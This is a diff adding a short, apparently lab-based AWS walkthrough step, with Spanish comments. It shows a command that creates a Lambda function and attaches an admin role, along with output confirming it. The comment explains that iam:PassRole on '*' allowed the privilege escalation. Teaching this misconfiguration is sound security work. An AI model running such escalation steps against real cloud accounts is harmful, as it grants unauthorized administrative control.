@@ -1,0 +1,7 @@
+# titulo: Pero sí puede crear una Lambda y pasarle el rol admin
+$ aws lambda create-function --function-name escalada \
+    --runtime python3.12 --handler lambda_function.handler \
+    --role arn:aws:iam::000000000000:role/rol-admin-lab \
+    --zip-file fileb://fn.zip --query '[FunctionName,Role,State]' --output text
+escalada	arn:aws:iam::000000000000:role/rol-admin-lab	Active
+# iam:PassRole sobre "*" dejó pasar rol-admin-lab. La función ya "es" admin.
